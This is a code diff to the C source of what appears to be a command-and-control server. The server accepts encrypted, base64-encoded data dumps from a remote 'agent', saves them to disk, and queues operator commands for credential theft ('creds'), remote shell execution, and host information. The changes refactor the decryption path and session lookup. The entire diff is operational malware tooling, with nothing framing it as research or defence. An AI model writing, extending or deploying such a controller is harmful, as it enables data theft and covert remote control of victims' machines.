@@ -24,6 +24,7 @@
 #include <stdlib.h>
 #include <string.h>
 #include <time.h>
+#include <sys/stat.h>
 
 #ifdef _WIN32
   #include <winsock2.h>
@@ -355,13 +356,22 @@ static void handle_request(int client_fd, const char *client_addr)
         }
 
         if (key_idx >= 0) {
-            /* Decrypt the dump */
-            unsigned char *dump_buf = (unsigned char *)malloc(DUMP_MAX_SIZE);
+            /* Base64 decode */
+            size_t b64_len = strlen(req.body);
+            size_t decoded_max = (b64_len * 3 / 4) + 16;
+            unsigned char *decoded = (unsigned char *)malloc(decoded_max);
+            size_t decoded_len = 0;
+            unsigned char *dump_buf = NULL;
             size_t dump_len = 0;
 
+            if (decoded &&
+                crypto_base64_decode(req.body, b64_len, decoded, &decoded_len) == 0) {
+                dump_buf = (unsigned char *)malloc(decoded_len);
+            }
             if (dump_buf &&
-                controller_decrypt(session_keys[key_idx], req.body,
-                                   dump_buf, &dump_len, DUMP_MAX_SIZE) == 0) {
+                crypto_aes_decrypt(session_keys[key_idx], decoded, decoded_len,
+                                   dump_buf, &dump_len) == 0) {
+                free(decoded);
                 /* Save to file */
                 if (save_dump(dump_buf, dump_len, "agent") == 0) {
                     printf("[controller] %s → POST /dump: %zu bytes saved\n",
@@ -370,6 +380,7 @@ static void handle_request(int client_fd, const char *client_addr)
                 snprintf(response_body, sizeof(response_body),
                          "{\"status\":\"ok\",\"bytes\":%zu}", dump_len);
             } else {
+                free(decoded);
                 status = 500;
                 snprintf(response_body, sizeof(response_body),
                          "{\"status\":\"error\",\"msg\":\"decrypt_failed\"}");
@@ -510,10 +521,7 @@ int main(void)
                 continue;
             }
             if (strcmp(line, "creds") == 0) {
-                session_t *s = NULL;
-                for (int i = 0; i < MAX_SESSIONS; i++) {
-                    if (sessions[i].active) { s = &sessions[i]; break; }
-                }
+                session_t *s = session_first_active();
                 if (s) {
                     int seq = session_next_seq(s->id);
                     queue_command(CMD_CREDS, "", seq);
@@ -525,10 +533,7 @@ int main(void)
                 continue;
             }
             if (strcmp(line, "shell_stop") == 0) {
-                session_t *s = NULL;
-                for (int i = 0; i < MAX_SESSIONS; i++) {
-                    if (sessions[i].active) { s = &sessions[i]; break; }
-                }
+                session_t *s = session_first_active();
                 if (s) {
                     int seq = session_next_seq(s->id);
                     queue_command(CMD_SHELL_STOP, "", seq);
@@ -539,10 +544,7 @@ int main(void)
                 continue;
             }
             if (strcmp(line, "info") == 0) {
-                session_t *s = NULL;
-                for (int i = 0; i < MAX_SESSIONS; i++) {
-                    if (sessions[i].active) { s = &sessions[i]; break; }
-                }
+                session_t *s = session_first_active();
                 if (s) {
                     int seq = session_next_seq(s->id);
                     queue_command(CMD_INFO, "", seq);
@@ -554,10 +556,7 @@ int main(void)
             }
 
             /* Default: shell command */
-            session_t *s = NULL;
-            for (int i = 0; i < MAX_SESSIONS; i++) {
-                if (sessions[i].active) { s = &sessions[i]; break; }
-            }
+            session_t *s = session_first_active();
             int seq = s ? session_next_seq(s->id) : 1;
             queue_command(CMD_SHELL, line, seq);
             printf("[controller] queued: shell \"%s\" (seq %d)\n", line, seq);
